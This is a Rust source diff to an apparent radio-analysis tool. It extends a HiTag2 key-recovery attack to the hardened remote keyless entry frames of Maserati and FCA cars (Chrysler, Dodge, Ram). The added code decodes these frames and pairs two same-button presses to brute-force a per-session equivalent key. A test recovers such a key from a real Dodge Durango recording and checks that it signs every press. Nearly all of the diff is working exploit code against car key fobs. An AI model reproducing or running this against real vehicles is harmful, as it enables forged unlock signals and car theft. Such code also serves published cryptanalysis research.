@@ -1236,6 +1236,13 @@ pub enum Hitag2Remote {
     FiatV1,
     RenaultV1,
     FiatV2,
+    /// The *hardened* HiTag2 RKE frame (`fiat_v2.rs`'s longer, XOR-checked frame — Maserati and the
+    /// US FCA cars: Chrysler, Dodge, Ram). A random 18-bit mask (MSK) sits in the high nonce bits
+    /// and is re-randomised by the ECU, defeating the plain Garcia attack (Benadjila et al. WOOT
+    /// 2017, `reports/`). The equivalent-key fold recovers a **per-session** key from two presses of
+    /// the **same button** that share the mask; the IV is `cnt<<4 | 0` (the one-hot button folds
+    /// into the key). See `docs/hitag2_hell.md`.
+    FiatV2Hardened,
     /// Hitag2 RKE (`hitag2_rke.rs`, the generic PCF7946/7947 RKE decoder, Garcia et al. 2016):
     /// same cipher and IV (`cnt<<4 | btn`) as Renault V1. **Unverified against a real remote** —
     /// the generic decoder spans several OEMs whose IV bit-packing may differ; a wrong IV only
@@ -1265,6 +1272,9 @@ impl Hitag2Frame {
     fn readings(&self) -> Vec<(u32, u8)> {
         match self.remote {
             Hitag2Remote::FiatV1 | Hitag2Remote::RenaultV1 | Hitag2Remote::Hitag2Rke => vec![(self.cnt, self.btn)],
+            // Hardened frame: IV = cnt<<4 | 0. The one-hot button and the random mask both fold into
+            // the per-session equivalent key, so the nonce carries only the counter.
+            Hitag2Remote::FiatV2Hardened => vec![(self.cnt & 0x3FF, 0)],
             Hitag2Remote::FiatV2 => {
                 let one_hot = match self.btn {
                     1 => 0x2,
@@ -1280,7 +1290,14 @@ impl Hitag2Frame {
 
     /// Fiat V1 and Renault V1 share frame and cipher; Fiat V2 pairs only with Fiat V2.
     fn same_family(&self, other: &Hitag2Frame) -> bool {
-        (self.remote == Hitag2Remote::FiatV2) == (other.remote == Hitag2Remote::FiatV2)
+        use Hitag2Remote::*;
+        match (self.remote, other.remote) {
+            // Hardened: the same frame AND the same button (the button folds into the session key).
+            (FiatV2Hardened, FiatV2Hardened) => self.btn == other.btn,
+            (FiatV2Hardened, _) | (_, FiatV2Hardened) => false,
+            // Fiat V2 pairs only with Fiat V2; Fiat V1 / Renault V1 / Hitag2 RKE interpair.
+            _ => (self.remote == FiatV2) == (other.remote == FiatV2),
+        }
     }
 }
 
@@ -1331,8 +1348,12 @@ pub fn frame_of(protocol: &str, signal: &DecodedSignal) -> Result<Hitag2Frame, S
     };
     if remote == Hitag2Remote::FiatV2 {
         let raw = frame14(signal).ok_or("not a valid Fiat V2 frame")?;
-        if super::fiat_v2::FiatV2Decoder::sends_hitag2_frame(&raw) {
-            return Err("a Maserati key's HiTag2 frame: its hop bit-layout in this longer frame is not decoded, so there is nothing to search".into());
+        // The hardened frame (Maserati / FCA): keystream at the inverted bits 69..=100, recovered as
+        // a per-session equivalent key (Benadjila et al.). The one-hot button is kept in `btn` only
+        // to pair two presses of the same button; the IV uses button 0 (see `readings`).
+        if let Some((btn, cnt, hop)) = super::fiat_v2::FiatV2Decoder::hardened_fields(&raw) {
+            let uid = u32::from_be_bytes([raw[2], raw[3], raw[4], raw[5]]);
+            return Ok(Hitag2Frame { remote: Hitag2Remote::FiatV2Hardened, uid, hop, cnt: u32::from(cnt), btn });
         }
         let fca = raw[6] & 0xF0 == 0xD0;
         let (hop, cnt) = if fca {
@@ -2219,5 +2240,49 @@ mod tests {
             assert_eq!(authenticator(got.key, got.uid, f.cnt, f.btn), f.hop, "press {:#X}", f.cnt);
         }
         eprintln!("Opel Vectra 2008: a key that signs all six presses, found in {:.0} min", secs / 60.0);
+    }
+
+    /// The hardened FCA HiTag2 frame, through the production path: a real Dodge Durango recording,
+    /// decoded by the registry, two same-button presses taken as `frame_of` sees them and paired by
+    /// `requests_for`, recovers a per-session equivalent key that signs every press of that session.
+    /// Nothing that identifies the key is asserted or printed — it is a real car's.
+    #[test]
+    #[ignore]
+    fn durango_hardened_key_from_two_presses() {
+        use crate::radio::demodulator::LevelDuration;
+        let dir = std::path::Path::new("REFERENCES/testers/2026-12-16_fca_hitag2");
+        if !dir.is_dir() {
+            eprintln!("Skip: recording not present");
+            return;
+        }
+        let text = std::fs::read_to_string(dir.join("durango_14-19.sub")).unwrap();
+        let pulses: Vec<LevelDuration> = text
+            .lines()
+            .filter_map(|l| l.strip_prefix("RAW_Data:"))
+            .flat_map(|l| l.split_whitespace().map(|v| v.parse::<i64>().unwrap()).collect::<Vec<_>>())
+            .map(|v| LevelDuration::new(v > 0, v.unsigned_abs() as u32))
+            .collect();
+        let mut reg = crate::protocols::ProtocolRegistry::new();
+        let frames: Vec<Hitag2Frame> = reg
+            .process_signal_stream(&pulses, 433_920_000)
+            .into_iter()
+            .filter(|(name, ..)| name == "Fiat V2")
+            .filter_map(|(name, d, _)| frame_of(&name, &d).ok())
+            .collect();
+        assert!(!frames.is_empty(), "no Fiat V2 frames decoded");
+        assert!(frames.iter().all(|f| f.remote == Hitag2Remote::FiatV2Hardened), "not read as hardened");
+
+        // Two presses of the first button, distinct counters in the same 1024-block (one mask session).
+        let b0 = frames[0].btn;
+        let mut grp: Vec<Hitag2Frame> = frames.iter().copied().filter(|f| f.btn == b0).collect();
+        grp.sort_by_key(|f| f.cnt);
+        grp.dedup_by_key(|f| f.cnt);
+        let (f1, f2) = (grp[0], grp[1]);
+        let reqs = requests_for(&f1, Some(&f2)).unwrap();
+        let (out, secs, _) = timed_recovery(&reqs);
+        let BruteForceOutcome::Found(got) = out else { panic!("no key recovered") };
+        let signs = grp.iter().filter(|f| authenticator(got.key, got.uid, f.cnt, 0) == f.hop).count();
+        assert_eq!(signs, grp.len(), "the equivalent key did not sign the whole session");
+        eprintln!("Durango hardened HiTag2: a per-session key signing all {} presses, found in {secs:.0} s", grp.len());
     }
 }
